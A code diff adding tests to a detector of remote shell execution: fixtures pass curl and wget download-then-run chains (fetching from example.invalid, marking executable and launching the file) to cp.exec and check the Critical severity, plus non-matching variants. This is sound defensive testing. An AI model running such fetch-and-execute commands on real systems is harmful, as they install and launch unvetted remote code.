@@ -67,6 +67,38 @@ describe('remote shell command execution context', () => {
     assert.equal(remoteFinding(source)?.severity, Severity.Critical);
   });
 
+  it('connects a download to execution of the same output file', () => {
+    const output = 'fixture-tool';
+    const download = 'curl -fsSLo fixture-tool https://example.invalid/fixture';
+    for (const command of [
+      download + ' && chmod +x ' + output + ' && ./' + output,
+      download + '\nnode ' + output,
+      'wget --quiet --output-document=fixture-tool https://example.invalid/fixture; ./fixture-tool',
+      'curl https://example.invalid/fixture -o fixture-tool.exe && FIXTURE-TOOL.EXE',
+    ]) {
+      const source = module + '\ncp.exec(' + JSON.stringify(command) + ');';
+      assert.equal(remoteFinding(source)?.severity, Severity.Critical);
+    }
+  });
+
+  it('requires an unbroken literal download-to-file chain', () => {
+    const url = 'https://example.invalid/fixture';
+    const download = 'curl -o fixture-tool ' + url;
+    for (const command of [
+      download + ' && ./different-tool',
+      download + ' && sha256sum -c fixture.sha256 && ./fixture-tool',
+      download + ' && cd subdir && ./fixture-tool',
+      download + ' || ./fixture-tool',
+      download + ' && "./fixture-tool".backup',
+      download + ' && fixture-tool',
+      'curl -o fixture-tool --referer ' + url + ' file:///tmp/local && ./fixture-tool',
+      'echo ' + JSON.stringify(download + ' && ./fixture-tool'),
+    ]) {
+      const source = module + '\ncp.exec(' + JSON.stringify(command) + ');';
+      assert.equal(remoteFinding(source), undefined, command);
+    }
+  });
+
   it('continues past a harmless detector signature to a real later execution', () => {
     const source = `${signature}\n${module}\ncp.exec(${JSON.stringify(command)});`;
     const signal = findRemoteShellExecution(source);
